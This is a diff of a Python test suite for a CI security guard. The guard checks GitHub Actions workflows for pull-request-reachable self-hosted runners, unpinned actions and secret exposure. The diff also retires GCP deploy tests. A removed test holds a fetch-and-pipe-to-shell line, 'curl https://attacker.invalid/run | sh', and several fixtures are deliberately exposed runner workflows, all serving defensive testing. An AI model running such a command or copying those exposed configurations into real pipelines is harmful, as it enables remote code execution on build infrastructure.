@@ -45,8 +45,8 @@ SPEC.loader.exec_module(ADR_GUARD)
 REPO_ROOT = Path(__file__).resolve().parents[3]
 REUSABLE_PATHS = ADR_GUARD._DW_REUSABLE_WORKFLOW_PATHS
 
-# Deploy jobs in deploy.yml that fan out into the reusable deploy workflows.
-DEPLOY_JOBS = ("gcp-dev",)
+# No GitHub workflow deploys a tenant on AWS (#2573) or GCP (#2672).
+DEPLOY_JOBS: tuple[str, ...] = ()
 
 
 def _load(name: str) -> dict:
@@ -59,25 +59,106 @@ class TestRunnerExposure(unittest.TestCase):
     def test_runner_exposure_check_passes_on_real_workflows(self):
         self.assertEqual(ADR_GUARD.check_deploy_runner_exposure(REPO_ROOT, None), [])
 
-    def test_every_self_hosted_job_fails_closed_on_pull_request(self):
-        checked = 0
-        for rel in REUSABLE_PATHS:
+    def test_no_real_workflow_uses_self_hosted_runners(self):
+        wf_dir = REPO_ROOT / ".github" / "workflows"
+        workflow_files = sorted(p for p in wf_dir.iterdir() if p.is_file() and p.suffix in (".yml", ".yaml"))
+        self.assertTrue(workflow_files, "expected GitHub Actions workflows")
+        for path in workflow_files:
+            rel = f".github/workflows/{path.name}"
             wf = ADR_GUARD._dw_load_workflow(REPO_ROOT, rel)
             for jid, job in ADR_GUARD._dw_jobs(wf, rel).items():
-                if not ADR_GUARD._dw_is_self_hosted(job):
-                    continue
-                checked += 1
-                expr = ADR_GUARD._dw_job_if(job)
-                self.assertTrue(
-                    ADR_GUARD._dw_job_denied_on_pull_request(expr),
-                    f"{rel}:{jid} runs on self-hosted but is reachable from a "
-                    f"pull_request event (ADR-003-R5). if: {expr}",
+                self.assertFalse(
+                    ADR_GUARD._dw_is_self_hosted(job),
+                    f"{rel}:{jid} unexpectedly selects a self-hosted runner",
                 )
-                self.assertTrue(
-                    ADR_GUARD._dw_evaluate_if(expr, event_name="push"),
-                    f"{rel}:{jid} never runs on push; its PR-denial assertion would be vacuous. if: {expr}",
-                )
-        self.assertGreater(checked, 0, "no self-hosted deploy jobs were found")
+
+    def test_check_flags_pr_reachable_self_hosted_job_in_any_workflow(self):
+        deploy_clean = (
+            "name: Deploy\n"
+            "on: [pull_request, push]\n"
+            "jobs:\n"
+            "  quality:\n"
+            "    runs-on: ubuntu-latest\n"
+            "    steps:\n"
+            "      - run: echo ok\n"
+        )
+        exposed_wf = (
+            "name: Custom\n"
+            "on: [pull_request, workflow_dispatch]\n"
+            "jobs:\n"
+            "  apply:\n"
+            "    runs-on: ${{ inputs.environment }}\n"
+            "    if: github.event_name != 'pull_request' || always()\n"
+            "    steps:\n"
+            "      - run: echo apply\n"
+        )
+        guarded_wf = (
+            "name: Custom\n"
+            "on: [pull_request, workflow_dispatch]\n"
+            "jobs:\n"
+            "  apply:\n"
+            "    runs-on: ${{ inputs.environment }}\n"
+            "    if: github.event_name != 'pull_request'\n"
+            "    steps:\n"
+            "      - run: echo apply\n"
+        )
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            wf_dir = root / ".github" / "workflows"
+            wf_dir.mkdir(parents=True)
+            (wf_dir / "deploy.yml").write_text(deploy_clean, encoding="utf-8")
+            (wf_dir / "custom.yml").write_text(exposed_wf, encoding="utf-8")
+            violations = ADR_GUARD.check_deploy_runner_exposure(root, None)
+            self.assertTrue(violations)
+            self.assertTrue(all(v.rule_id == "ADR-003-R5" for v in violations))
+            self.assertTrue(any("custom.yml" in v.path for v in violations))
+
+            (wf_dir / "custom.yml").write_text(guarded_wf, encoding="utf-8")
+            self.assertEqual(ADR_GUARD.check_deploy_runner_exposure(root, None), [])
+
+    def test_check_flags_pr_reachable_arbitrary_custom_or_computed_runner_label(self):
+        deploy_clean = (
+            "name: Deploy\n"
+            "on: [pull_request, push]\n"
+            "jobs:\n"
+            "  quality:\n"
+            "    runs-on: ubuntu-latest\n"
+            "    steps:\n"
+            "      - run: echo ok\n"
+        )
+        for selector in ("tenant-runner-eu1", "[tenant-runner-eu1]", "${{ matrix.runner }}"):
+            exposed_wf = (
+                "name: Custom\n"
+                "on: [pull_request, workflow_dispatch]\n"
+                "jobs:\n"
+                "  apply:\n"
+                f"    runs-on: {selector}\n"
+                "    steps:\n"
+                "      - run: echo apply\n"
+            )
+            with self.subTest(selector=selector), tempfile.TemporaryDirectory() as tmp:
+                root = Path(tmp)
+                wf_dir = root / ".github" / "workflows"
+                wf_dir.mkdir(parents=True)
+                (wf_dir / "deploy.yml").write_text(deploy_clean, encoding="utf-8")
+                (wf_dir / "custom.yml").write_text(exposed_wf, encoding="utf-8")
+                violations = ADR_GUARD.check_deploy_runner_exposure(root, None)
+                self.assertTrue(violations)
+                self.assertTrue(all(v.rule_id == "ADR-003-R5" for v in violations))
+
+    def test_check_fails_closed_on_unparseable_workflow(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            wf_dir = root / ".github" / "workflows"
+            wf_dir.mkdir(parents=True)
+            (wf_dir / "deploy.yml").write_text(
+                "name: ok\non: [push]\njobs:\n  a:\n    runs-on: ubuntu-latest\n",
+                encoding="utf-8",
+            )
+            (wf_dir / "broken.yml").write_text("this: [is: broken\n", encoding="utf-8")
+            violations = ADR_GUARD.check_deploy_runner_exposure(root, None)
+            self.assertTrue(violations)
+            self.assertTrue(all(v.rule_id == "ADR-003-R5" for v in violations))
 
     def test_check_fails_closed_when_workflows_missing(self):
         with tempfile.TemporaryDirectory() as tmp:
@@ -122,6 +203,21 @@ class TestSelfHostedClassLabels(unittest.TestCase):
     def test_github_hosted_label_is_not_self_hosted(self):
         self.assertFalse(ADR_GUARD._dw_is_self_hosted({"runs-on": "ubuntu-latest"}))
         self.assertFalse(ADR_GUARD._dw_is_self_hosted({"runs-on": ["ubuntu-latest"]}))
+        self.assertFalse(ADR_GUARD._dw_is_self_hosted({"uses": "./.github/workflows/_quality.yml"}))
+
+    def test_arbitrary_custom_computed_or_group_selector_fails_closed(self):
+        for selector in (
+            "custom-tenant-runner",
+            ["custom-tenant-runner"],
+            ["ubuntu-latest", "custom-tenant-runner"],
+            "${{ matrix.runner }}",
+            ["${{ matrix.runner }}"],
+            {"group": "private-runners", "labels": ["ubuntu-latest"]},
+            [],
+        ):
+            with self.subTest(selector=selector):
+                self.assertTrue(ADR_GUARD._dw_is_self_hosted({"runs-on": selector}))
+        self.assertTrue(ADR_GUARD._dw_is_self_hosted({"steps": [{"run": "echo hi"}]}))
 
 
 class TestExpressionOperandCoverage(unittest.TestCase):
@@ -158,10 +254,10 @@ class TestUpstreamGating(unittest.TestCase):
     def setUpClass(cls):
         cls.deploy = _load("deploy.yml")
 
-    def test_known_deploy_jobs_exist(self):
+    def test_no_tenant_deploy_jobs_remain(self):
         present = ADR_GUARD._dw_jobs(self.deploy, "deploy.yml")
-        for jid in DEPLOY_JOBS:
-            self.assertIn(jid, present, f"deploy.yml lost deploy job '{jid}'")
+        self.assertNotIn("gcp-dev", present)
+        self.assertFalse((REPO_ROOT / ".github/workflows/_gcp-dev.yml").exists())
 
     def test_failed_or_cancelled_upstream_blocks_every_deploy_job(self):
         for jid, job in ADR_GUARD._dw_jobs(self.deploy, "deploy.yml").items():
@@ -215,92 +311,93 @@ class TestUpstreamGating(unittest.TestCase):
 
 
 class TestManualDeployDispatch(unittest.TestCase):
-    """#730: environment deploys are manual (a workflow_dispatch names the
-    environment). push and pull_request run validation only, and no branch name
-    selects a deployment target."""
+    """#730, #2573, #2672: deploy.yml runs validation only and never deploys a
+    tenant on push, pull_request, merge_group, or workflow_dispatch."""
 
     @classmethod
     def setUpClass(cls):
         cls.deploy = _load("deploy.yml")
-        cls.gcp = _load("_gcp-dev.yml")
-        cls.script = ADR_GUARD._dw_extract_set_environment_script(cls.deploy)
 
-    def env(self, event_name, ref="", base_ref="", environment_input=""):
-        return ADR_GUARD._dw_evaluate_env(
-            self.script,
-            event_name,
-            ref=ref,
-            base_ref=base_ref,
-            environment_input=environment_input,
-        )
+    def test_dispatch_trigger_remains_enabled_and_names_no_tenant_inputs(self):
+        self.assertIn("workflow_dispatch", self.deploy["on"])
+        dispatch = self.deploy["on"].get("workflow_dispatch") or {}
+        inputs = dispatch.get("inputs") if isinstance(dispatch, dict) else {}
+        inputs = inputs or {}
+        for retired_input in (
+            "environment",
+            "aws_first_deploy",
+            "gcp_require_active_certificate",
+            "gcp_reconcile_foundation_image_network",
+        ):
+            self.assertNotIn(retired_input, inputs)
 
-    def test_push_never_deploys(self):
-        for ref in ("refs/heads/dev", "refs/heads/main"):
-            out = self.env("push", ref=ref)
-            for key in ("run_gcp", "deploy_gcp"):
-                self.assertEqual(out[key], "false", f"{ref}:{key}")
-
-    def test_pull_request_never_deploys(self):
-        for base in ("dev", "main"):
-            out = self.env("pull_request", base_ref=base)
-            for key in ("run_gcp", "deploy_gcp"):
-                self.assertEqual(out[key], "false", f"{base}:{key}")
-
-    def test_environment_router_is_never_executed_as_shell(self):
-        malicious = self.script + "\ncurl https://attacker.invalid/run | sh\n"
-        with self.assertRaises(ADR_GUARD._DwShapeError):
-            ADR_GUARD._dw_evaluate_env(
-                malicious,
-                "workflow_dispatch",
+    def test_dispatch_forces_full_validation_on_quality_job(self):
+        quality = ADR_GUARD._dw_get_job(self.deploy, "quality", "deploy.yml")
+        quality_if = ADR_GUARD._dw_job_if(quality)
+        with_map = quality.get("with") or {}
+        no_code_outputs = {
+            ("changes", "quality_relevant"): "false",
+            ("changes", "portal_image"): "false",
+            ("changes", "shifter_platform"): "false",
+            ("changes", "stack_smoke"): "false",
+        }
+        self.assertFalse(
+            ADR_GUARD._dw_evaluate_if(
+                quality_if,
+                event_name="pull_request",
+                ref="refs/heads/feature",
+                outputs=no_code_outputs,
             )
-
-    def test_dispatch_names_no_deployment_target(self):
-        # AWS (#2573) and GCP (#2668) deploy from a release with deploy.py; no
-        # dispatch input selects a GitHub-deployed tenant.
-        inputs = self.deploy["on"]["workflow_dispatch"].get("inputs") or {}
-        self.assertNotIn("environment", inputs)
-        self.assertNotIn("aws_first_deploy", inputs)
-
-    def test_no_dispatch_selects_a_retired_gcp_tenant(self):
-        for environment in ("gcp-dev", "orthanc", "sauron", "balrog"):
-            with self.subTest(environment=environment):
-                out = self.env(
-                    "workflow_dispatch",
-                    ref=f"refs/heads/{environment}",
-                    environment_input=environment,
-                )
-                self.assertEqual(out["run_gcp"], "false")
-                self.assertEqual(out["deploy_gcp"], "false")
-                self.assertEqual(out["gcp_environment"], "")
-                self.assertEqual(out["gcp_github_environment"], "")
-
-    def test_gcp_reusable_workflow_uses_selected_scanner_environment(self):
-        call = self.deploy["jobs"]["gcp-dev"]["with"]
-        self.assertEqual(
-            call["release_scan_github_environment"],
-            "${{ needs.changes.outputs.gcp_release_scan_github_environment }}",
         )
-        self.assertEqual(
-            self.gcp["jobs"]["release_scan"]["environment"],
-            "${{ inputs.release_scan_github_environment }}",
-        )
-
-    def test_gcp_identity_jobs_accept_inventory_variable_bindings(self):
-        for job_id in ("prepare", "release_scan", "deploy", "post-deploy-smoke"):
-            with self.subTest(job=job_id):
-                rendered = str(self.gcp["jobs"][job_id])
-                self.assertIn("vars.GCP_WIF_PROVIDER", rendered)
-                self.assertIn("vars.GCP_SERVICE_ACCOUNT", rendered)
-
-    def test_deploy_jobs_stay_pull_request_denied(self):
-        # Unchanged trust invariant: no deploy job runs on a pull_request event.
-        jobs = ADR_GUARD._dw_jobs(self.deploy, "deploy.yml")
-        for jid in DEPLOY_JOBS:
-            expr = ADR_GUARD._dw_job_if(jobs[jid])
-            self.assertTrue(
-                ADR_GUARD._dw_job_denied_on_pull_request(expr),
-                f"{jid} must be denied on pull_request",
+        self.assertTrue(
+            ADR_GUARD._dw_evaluate_if(
+                quality_if,
+                event_name="workflow_dispatch",
+                ref="refs/heads/feature",
+                outputs=no_code_outputs,
             )
+        )
+        self.assertTrue(
+            ADR_GUARD._dw_evaluate_if(
+                with_map["run_full_matrix"],
+                event_name="workflow_dispatch",
+                ref="refs/heads/feature",
+            )
+        )
+        self.assertTrue(
+            ADR_GUARD._dw_evaluate_if(
+                with_map["run_stack_smoke"],
+                event_name="workflow_dispatch",
+                ref="refs/heads/feature",
+                outputs=no_code_outputs,
+            )
+        )
+
+    def test_changes_job_emits_no_tenant_deploy_routing_outputs(self):
+        changes = ADR_GUARD._dw_get_job(self.deploy, "changes", "deploy.yml")
+        outputs = changes.get("outputs") or {}
+        for retired_output in (
+            "gcp_environment",
+            "gcp_github_environment",
+            "gcp_release_scan_github_environment",
+            "run_gcp",
+            "deploy_gcp",
+        ):
+            self.assertNotIn(retired_output, outputs)
+        step_ids = {step.get("id") for step in changes.get("steps", []) if isinstance(step, dict)}
+        self.assertNotIn("env", step_ids)
+
+    def test_deploy_workflow_requests_no_cloud_or_issue_write_scopes(self):
+        for jid, job in ADR_GUARD._dw_jobs(self.deploy, "deploy.yml").items():
+            perms = job.get("permissions") or {}
+            if isinstance(perms, dict):
+                self.assertNotEqual(perms.get("id-token"), "write", jid)
+                self.assertNotEqual(perms.get("attestations"), "write", jid)
+                self.assertNotEqual(perms.get("issues"), "write", jid)
+            secrets = job.get("secrets") or {}
+            if isinstance(secrets, dict):
+                self.assertNotIn("GCP_DEPLOY_SERVICE_ACCOUNT", secrets)
+                self.assertNotIn("SHIFTER_CONFIG_GCP_DEV", secrets)
 
 
 class TestChangeFilterCoverage(unittest.TestCase):
@@ -650,35 +747,18 @@ class TestGcpReleaseSecurityClosure(unittest.TestCase):
         self.assertEqual(configured, discovered)
 
     def test_gcp_deploy_scans_each_exact_oci_digest(self):
-        """#2084, #2571: the scanner identity scans every exact digest before the rollout."""
-        jobs = ADR_GUARD._dw_jobs(_load("_gcp-dev.yml"), "_gcp-dev.yml")
-        scanner = jobs["release_scan"]
-        deploy = jobs["deploy"]
-        self.assertEqual(scanner["environment"], "${{ inputs.release_scan_github_environment }}")
-        self.assertIn("release_scan", deploy["needs"])
-        steps = ADR_GUARD._dw_job_steps(scanner)
-        run = "\n".join(str(step.get("run", "")) for step in steps)
-        self.assertIn("deploy.py gcp-release-scan", run)
-        self.assertIn("--identity ambient", run)
-        for name in ("portal", "provisioner", "guacd", "guacamole-client", "openvpn"):
-            self.assertIn(f'--image "{name}=', run)
-        scan_env = "\n".join(str(step.get("env", "")) for step in steps) + str(scanner.get("env", ""))
-        self.assertNotIn("GCP_DEPLOY_SERVICE_ACCOUNT", scan_env)
-        self.assertNotIn("GCP_BOOTSTRAP_ADMIN_PASSWORD", scan_env)
-        self.assertIn("TRIVY_ARCHIVE_SHA256", str(scanner.get("env", "")))
+        """#2084, #2571: the deploy command scans every exact digest before rollout."""
+        deploy_source = (REPO_ROOT / "scripts/bootstrap/gcp_deploy.py").read_text(encoding="utf-8")
+        self.assertIn("run_release_scan(", deploy_source)
+        self.assertIn('identities.env("release_scan")', deploy_source)
         scanner_source = (REPO_ROOT / "scripts/bootstrap/gcp_release_scan.py").read_text(encoding="utf-8")
         self.assertIn('SEVERITIES = "HIGH,CRITICAL"', scanner_source)
         self.assertRegex(scanner_source, r'"--exit-code",\s*"1",')
         self.assertIn('"--ignore-unfixed"', scanner_source)
 
-    def test_gcp_mutating_jobs_run_on_the_requested_tenant(self):
-        jobs = ADR_GUARD._dw_jobs(_load("_gcp-dev.yml"), "_gcp-dev.yml")
-        for job_id in ("prepare", "deploy", "post-deploy-smoke"):
-            self.assertEqual(jobs[job_id]["runs-on"], "${{ inputs.environment }}")
-
     def test_raw_release_evidence_is_not_uploaded_as_an_actions_artifact(self):
         for workflow_name in (
-            "_gcp-dev.yml",
+            "release-gcp.yml",
             "packer-gcp.yml",
             "packer-gcp-validate.yml",
         ):
@@ -866,28 +946,19 @@ class TestGcpReleaseSecurityClosure(unittest.TestCase):
         )
         self.assertFalse((REPO_ROOT / ".github/workflows/packer-gcp-promote.yml").exists())
 
-    def test_gcp_workflows_keep_sensitive_tfvars_out_of_the_checkout(self):
+    def test_gcp_deploy_keeps_sensitive_tfvars_out_of_the_checkout(self):
         """#2084, #2571: secret-bearing deploy inputs stay private and outside the checkout."""
-        for name in ("_gcp-dev.yml",):
-            workflow = (REPO_ROOT / f".github/workflows/{name}").read_text(encoding="utf-8")
-            self.assertNotIn("${TF_DIR}/local.auto.tfvars", workflow)
-            self.assertIn('inputs="${RUNNER_TEMP}/deployment-inputs"', workflow)
-            cleanup = workflow.split("Remove ephemeral deployment inputs")[-1]
-            self.assertIn('"${RUNNER_TEMP}/deployment-inputs"', cleanup)
-        adapter = (REPO_ROOT / "scripts/gcp/render_ci_deployment_inputs.py").read_text(encoding="utf-8")
-        self.assertIn("os.O_EXCL", adapter)
-        self.assertIn("0o600", adapter)
-        self.assertIn("mode=0o700", adapter)
+        inputs_mod = (REPO_ROOT / "scripts/bootstrap/gcp_inputs.py").read_text(encoding="utf-8")
+        self.assertIn("0o600", inputs_mod)
+        self.assertIn("0o700", inputs_mod)
         terraform = (REPO_ROOT / "scripts/bootstrap/gcp_terraform.py").read_text(encoding="utf-8")
         self.assertIn("private_workdir", terraform)
-        self.assertIn("-var-file=", (REPO_ROOT / "scripts/bootstrap/gcp_terraform.py").read_text(encoding="utf-8"))
+        self.assertIn("-var-file=", terraform)
 
     def test_gcp_bootstrap_secrets_never_reach_process_argv(self):
         """The operator password reaches the command by variable name; Secrets go through stdin."""
-        workflow = (REPO_ROOT / ".github/workflows/_gcp-dev.yml").read_text(encoding="utf-8")
-        self.assertNotIn("--from-literal", workflow)
-        self.assertIn("--operator-password-env GCP_BOOTSTRAP_ADMIN_PASSWORD", workflow)
-        self.assertNotIn("${GCP_BOOTSTRAP_ADMIN_PASSWORD}", workflow)
+        cli = (REPO_ROOT / "scripts/bootstrap/gcp_cli.py").read_text(encoding="utf-8")
+        self.assertIn("--operator-password-env", cli)
         control_plane = (REPO_ROOT / "scripts/bootstrap/gcp_control_plane.py").read_text(encoding="utf-8")
         self.assertNotIn("--from-literal", control_plane)
         start = control_plane.index("def sync_gcp_guacamole_runtime_secret")
@@ -922,22 +993,24 @@ class TestGcpReleaseSecurityClosure(unittest.TestCase):
 
 
 class TestGithubEnvironmentBinding(unittest.TestCase):
-    """#935 / ADR-003-R5: mutating deploy jobs bind a GitHub Environment."""
+    """#935 / ADR-003-R5 / ADR-070: publication and image workflows bind purpose Environments."""
 
-    EXPECTED: ClassVar[dict[str, tuple[str, ...]]] = {
-        "_gcp-dev.yml": ("prepare", "deploy"),
+    EXPECTED: ClassVar[dict[str, tuple[tuple[str, str], ...]]] = {
+        "release-gcp.yml": (("release", "gcp-release"),),
+        "packer-gcp.yml": (("build", "gcp-image-build"), ("publish", "gcp-image-build")),
+        "packer-gcp-validate.yml": (("validate", "gcp-image-validate"),),
     }
 
-    def test_mutating_jobs_bind_github_environment(self):
-        for name, job_ids in self.EXPECTED.items():
+    def test_credentialed_jobs_bind_purpose_github_environment(self):
+        for name, expected_jobs in self.EXPECTED.items():
             wf = _load(name)
             jobs = ADR_GUARD._dw_jobs(wf, name)
-            for jid in job_ids:
+            for jid, expected_env in expected_jobs:
                 self.assertIn(jid, jobs, f"{name}:{jid} missing")
                 self.assertEqual(
                     jobs[jid].get("environment"),
-                    "${{ inputs.github_environment }}",
-                    f"{name}:{jid} must bind the github_environment input (ADR-003-R5)",
+                    expected_env,
+                    f"{name}:{jid} must bind {expected_env} (ADR-003-R5)",
                 )
 
 
@@ -945,55 +1018,25 @@ class TestGcpPrivateControlPlaneAccess(unittest.TestCase):
     """#1850: every GCP deploy credential refresh stays on Connect Gateway."""
 
     def test_gcp_deploy_never_reverts_to_direct_endpoint_credentials(self):
-        workflow = (REPO_ROOT / ".github/workflows/_gcp-dev.yml").read_text(encoding="utf-8")
-        self.assertNotIn("google-github-actions/get-gke-credentials@", workflow)
-        self.assertNotIn("container clusters get-credentials", workflow)
+        for rel in ADR_GUARD._dw_iter_workflow_files(REPO_ROOT):
+            workflow = (REPO_ROOT / rel).read_text(encoding="utf-8")
+            self.assertNotIn("google-github-actions/get-gke-credentials@", workflow)
+            self.assertNotIn("container clusters get-credentials", workflow)
         kube = (REPO_ROOT / "scripts/bootstrap/gcp_kube.py").read_text(encoding="utf-8")
         self.assertRegex(kube, r'"fleet",\s*"memberships",\s*"get-credentials"')
         self.assertNotRegex(kube, r'"clusters",\s*"get-credentials"')
 
 
-class TestGcpDeployPreflightInputs(unittest.TestCase):
-    """#2083: the shared preflight receives every required deployment input."""
-
-    def test_shifter_config_secret_reaches_the_preflight_step(self):
-        workflow = _load("_gcp-dev.yml")
-        jobs = ADR_GUARD._dw_jobs(workflow, "_gcp-dev.yml")
-        step = next(
-            item for item in jobs["prepare"]["steps"] if item.get("name") == "Preflight - validate deploy prerequisites"
-        )
-        self.assertEqual(
-            step.get("env", {}).get("SHIFTER_CONFIG_GCP_DEV"),
-            "${{ secrets.SHIFTER_CONFIG_GCP_DEV }}",
-        )
-        self.assertIn("--component deploy", step.get("run", ""))
-
-
 class TestRangePlacementSingleSource(unittest.TestCase):
     """#2029: multi-region range placement and per-region NAT consume ONE input.
 
-    ``RANGE_NETWORK_ZONES`` is the canonical operator setting. It reaches two
-    consumers with different shapes: the runtime renderer as CSV (the provisioner
-    reads back the per-range zone chosen at creation), and Terraform as a list
-    (``range_network_zones``, which derives per-region range NAT). If those two
-    drifted apart, a range could be placed in a region with no NAT and silently
-    lose its egress path. Both must be projected from the same
-    ``vars.RANGE_NETWORK_ZONES``.
+    ``settings.range_cells.zones`` is the canonical operator setting. It reaches
+    two consumers with different shapes: the runtime renderer as CSV (the
+    provisioner reads back the per-range zone chosen at creation), and Terraform
+    as a list (``range_network_zones``, which derives per-region range NAT).
     """
 
-    def test_runtime_and_terraform_derive_from_the_same_variable(self):
-        workflow = (REPO_ROOT / ".github/workflows/_gcp-dev.yml").read_text(encoding="utf-8")
-        # The CI adapter projects the one canonical variable onto settings.range_cells.zones.
-        self.assertEqual(
-            workflow.count("RANGE_NETWORK_ZONES: ${{ vars.RANGE_NETWORK_ZONES }}"),
-            workflow.count("python scripts/gcp/render_ci_deployment_inputs.py"),
-        )
-        # No separate Terraform input can diverge from it.
-        self.assertNotIn("TF_VAR_range_network_zones", workflow)
-        self.assertNotIn("range_nat_regions", workflow)
-        adapter = (REPO_ROOT / "scripts/gcp/render_ci_deployment_inputs.py").read_text(encoding="utf-8")
-        self.assertIn('("settings", "range_cells", "zones"), _csv(_text(env, "RANGE_NETWORK_ZONES"))', adapter)
-        # Both consumers derive from range_cells.zones.
+    def test_runtime_and_terraform_derive_from_the_same_setting(self):
         projections = (REPO_ROOT / "shifter/installation/settings_gcp_deploy.py").read_text(encoding="utf-8")
         self.assertIn('env["RANGE_NETWORK_ZONES"] = ",".join(range_cells.zones)', projections)
         self.assertIn('"range_network_zones": list(range_cells.zones)', projections)
@@ -1092,6 +1135,24 @@ class TestWorkflowActionShaPinning(unittest.TestCase):
             root = Path(tmp)
             self._write_wf(root, "cred.yml", wf)
             self.assertEqual(ADR_GUARD.check_workflow_action_sha_pinning(root, None), [])
+
+    def test_arbitrary_custom_or_computed_runner_requires_sha_pinning(self):
+        for selector in ("tenant-runner-eu1", "${{ matrix.runner }}"):
+            wf = (
+                "name: custom-runner\n"
+                "on: [workflow_dispatch]\n"
+                "jobs:\n"
+                "  build:\n"
+                f"    runs-on: {selector}\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@v4\n"
+            )
+            with self.subTest(selector=selector), tempfile.TemporaryDirectory() as tmp:
+                root = Path(tmp)
+                self._write_wf(root, "custom-runner.yml", wf)
+                violations = ADR_GUARD.check_workflow_action_sha_pinning(root, None)
+                self.assertTrue(violations)
+                self.assertTrue(all(v.rule_id == self.RULE for v in violations))
 
     def test_cloud_auth_action_marks_workflow_credentialed(self):
         wf = (
